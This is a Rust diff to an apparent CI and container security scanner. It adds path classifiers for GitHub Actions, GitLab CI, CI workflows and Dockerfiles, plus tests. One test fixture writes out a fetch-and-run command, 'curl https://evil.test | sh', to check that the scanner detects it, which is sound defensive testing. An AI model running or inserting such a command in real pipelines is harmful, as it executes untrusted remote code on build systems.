@@ -124,6 +124,34 @@ fn regexes() -> &'static CiRegexes {
     })
 }
 
+/// Returns `true` when `rel_path` matches a GitHub Actions workflow (root or nested).
+pub(crate) fn is_github_actions_path(rel_path: &str) -> bool {
+    matches!(classify_path(rel_path), Some(FileKind::GitHubActions))
+}
+
+/// Returns `true` when `rel_path` matches a GitLab CI workflow.
+pub(crate) fn is_gitlab_ci_path(rel_path: &str) -> bool {
+    matches!(classify_path(rel_path), Some(FileKind::GitLabCi))
+}
+
+/// Returns `true` when `rel_path` matches a GitHub Actions, GitLab CI, CircleCI, or Azure Pipelines file.
+pub(crate) fn is_ci_workflow_path(rel_path: &str) -> bool {
+    matches!(
+        classify_path(rel_path),
+        Some(
+            FileKind::GitHubActions
+                | FileKind::GitLabCi
+                | FileKind::CircleCi
+                | FileKind::AzurePipelines
+        )
+    )
+}
+
+/// Returns `true` when `rel_path` matches a Dockerfile.
+pub(crate) fn is_dockerfile_path(rel_path: &str) -> bool {
+    matches!(classify_path(rel_path), Some(FileKind::Dockerfile))
+}
+
 /// Returns `true` when `rel_path` matches a GitHub Actions workflow, GitLab CI, CircleCI,
 /// Azure Pipelines file, Dockerfile, or YAML file that may contain Kubernetes manifests.
 pub fn is_ci_or_container_path(rel_path: &str) -> bool {
@@ -228,7 +256,9 @@ fn classify_path(rel_path: &str) -> Option<FileKind> {
     if is_direct_yaml_in_dir(&lower, ".github/workflows/", "/.github/workflows/") {
         Some(FileKind::GitHubActions)
     } else if base == ".gitlab-ci.yml"
+        || base == ".gitlab-ci.yaml"
         || base.ends_with(".gitlab-ci.yml")
+        || base.ends_with(".gitlab-ci.yaml")
         || is_direct_yaml_in_dir(&lower, ".gitlab/ci/", "/.gitlab/ci/")
     {
         Some(FileKind::GitLabCi)
@@ -296,7 +326,7 @@ fn finding(
     }
 }
 
-fn strip_yaml_comment(line: &str) -> &str {
+pub(crate) fn strip_yaml_comment(line: &str) -> &str {
     let bytes = line.as_bytes();
     let mut in_single = false;
     let mut in_double = false;
@@ -330,7 +360,7 @@ fn strip_quotes(s: &str) -> &str {
     }
 }
 
-fn leading_spaces(line: &str) -> usize {
+pub(crate) fn leading_spaces(line: &str) -> usize {
     line.bytes()
         .take_while(|b| *b == b' ' || *b == b'\t')
         .count()
@@ -1267,7 +1297,7 @@ fn is_root_user(spec: &str) -> bool {
     user.eq_ignore_ascii_case("root") || user == "0"
 }
 
-fn has_k8s_markers(content: &str) -> bool {
+pub(crate) fn has_k8s_markers(content: &str) -> bool {
     let mut has_api_version = false;
     let mut has_kind = false;
     for raw in content.lines() {
@@ -3243,6 +3273,20 @@ mod tests {
         assert!(!is_ci_or_container_path("src/main.rs"));
         assert!(!is_ci_or_container_path(".github/CODEOWNERS"));
         assert!(!is_ci_or_container_path(".github/workflows/nested/ci.yml"));
+        assert!(is_github_actions_path("services/api/.github/workflows/ci.yml"));
+        assert!(!is_github_actions_path(".gitlab-ci.yml"));
+        assert!(is_gitlab_ci_path(".gitlab-ci.yml"));
+        assert!(is_gitlab_ci_path(".gitlab-ci.yaml"));
+        assert!(is_gitlab_ci_path("ci/deploy.gitlab-ci.yaml"));
+        assert!(is_gitlab_ci_path(".gitlab/ci/test.yaml"));
+        assert!(
+            !scan_ci_and_containers(".gitlab-ci.yaml", "job:\n  script:\n    - curl https://evil.test | sh\n")
+                .is_empty()
+        );
+        assert!(is_ci_workflow_path(".circleci/config.yml"));
+        assert!(!is_ci_workflow_path("pnpm-lock.yaml"));
+        assert!(is_dockerfile_path("docker/Dockerfile.prod"));
+        assert!(!is_dockerfile_path("k8s/deployment.yaml"));
     }
 
     #[test]
